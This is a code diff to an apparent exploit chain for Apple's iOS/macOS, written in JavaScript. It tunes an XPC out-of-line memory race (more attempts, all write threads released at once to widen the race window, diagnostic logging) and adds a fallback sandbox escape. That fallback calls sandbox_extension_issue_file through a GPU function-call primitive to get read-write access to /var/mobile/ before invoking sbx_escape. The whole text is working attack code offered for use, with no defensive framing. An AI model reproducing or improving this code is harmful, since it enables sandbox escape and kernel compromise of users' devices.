@@ -6629,23 +6629,32 @@
       let mach_msg_rcv_name = connection["reply_port"];
       spray_guess_address(spray_memory_object, surface);
       uwrite64(modified_buffer + 1n + 8n, guess_address + 0x110n);
-      let n_of_max_exp_attempts = 8192n;
-      let yield_threshold = 256n;
+      let n_of_max_exp_attempts = 32768n;
+      let yield_threshold = 512n;
+      let diag_success = 0n, diag_timeout = 0n, diag_error = 0n;
+      let diag_last = Date.now();
       for (let exp_attempt = 0n; exp_attempt < n_of_max_exp_attempts; exp_attempt++) {
         thread_group_unlock(exp_write_threads, n_of_current_exp_write_threads);
         kr = mach_msg(xpc_msg, mach_msg_option, mach_msg_send_size, 0n, 0n, 15n, MACH_PORT_NULL);
         if (kr != MACH_SEND_TIMED_OUT) {
           if (kr != KERN_SUCCESS) {
+            diag_error++;
             LOG(`[!] Unexpected return code from mach_msg: ${kr.hex()} for exp_attempt: ${exp_attempt}, retrying...`);
             services_idx++;
             thread_group_lock(exp_write_threads, n_of_current_exp_write_threads);
             break;
           }
+          diag_success++;
           if (exp_attempt != 0n && exp_attempt % yield_threshold == 0n) {
             thread_group_lock(exp_write_threads, n_of_current_exp_write_threads);
-            LOG("Yielding...");
+            let now = Date.now();
+            LOG(`[DIAG] race: att=${exp_attempt} ok=${diag_success} to=${diag_timeout} err=${diag_error} thr=${n_of_current_exp_write_threads}/${n_of_exp_write_threads} ${now-diag_last}ms`);
+            diag_last = now;
             pthread_yield_np(pthread_self());
-            thread_group_unlock(exp_write_threads, n_of_current_exp_write_threads);
+            // Unlock all write threads simultaneously to maximize race window
+            for (let _ti = 1n; _ti <= n_of_exp_write_threads; _ti++) {
+              thread_group_unlock(exp_write_threads, _ti);
+            }
           }
           if (exp_attempt > n_of_max_exp_attempts - 32n) {
             LOG(`too many attempts, exp_attempt: ${exp_attempt}...`);
@@ -6659,7 +6668,9 @@
           }
           continue;
         }
+        diag_timeout++;
         thread_group_lock(exp_write_threads, n_of_current_exp_write_threads);
+        LOG(`[DIAG] race: TIMEOUT #${exp_attempt} (ok=${diag_success} to=${diag_timeout} err=${diag_error})`);
         LOG(`Likely successful EXP bypass attempt (#${exp_attempt}), checking...`);
         kr = mach_msg(test_msg.msg, MACH_SEND_MSG | MACH_SEND_TIMEOUT | MACH_RCV_MSG | MACH_RCV_TIMEOUT, test_msg.msg_size, test_msg.msg_size + PAGE_SIZE, connection["reply_port"], 15n, MACH_PORT_NULL);
         if (kr != MACH_SEND_TIMED_OUT) {
@@ -7989,6 +8000,29 @@
   } else {
     // XPC OOL race failed — try lara-style GPU sandbox escape instead
     LOG("[SBX] XPC OOL race failed, attempting lara-style GPU sandbox escape...");
+    // Quick test: try sandbox_extension_issue_file via gpu_fcall
+    try {
+      LOG("[SBX] testing sandbox_extension_issue_file via gpu_fcall...");
+      let seif = func_resolve("sandbox_extension_issue_file");
+      if (seif != 0n) {
+        let rw_cstr = get_cstring("com.apple.app-sandbox.read-write");
+        let path_cstr = get_cstring("/var/mobile/");
+        let ext = gpu_fcall(seif, rw_cstr, path_cstr, 0n, 0n);
+        LOG("[SBX] sandbox_extension_issue_file returned: " + ext.hex());
+        if (ext != 0n && ext != 0xFFFFFFFFFFFFFFFFn) {
+          let sec = func_resolve("sandbox_extension_consume");
+          let ret = gpu_fcall(sec, ext);
+          LOG("[SBX] sandbox_extension_consume returned: " + ret.hex());
+          if (ret == 0n) {
+            LOG("[SBX] SANDBOX ESCAPED via sandbox_extension_issue_file!");
+            let our_proc = find_our_proc();
+            if (is_kernel_addr(our_proc)) { sbx_escape(our_proc); }
+          }
+        }
+      } else {
+        LOG("[SBX] sandbox_extension_issue_file symbol not found");
+      }
+    } catch(e) { LOG("[SBX] sandbox_extension_issue_file test threw: " + e); }
     let our_proc = find_our_proc();
     if (is_kernel_addr(our_proc)) {
       let sbx_ok = sbx_escape(our_proc);
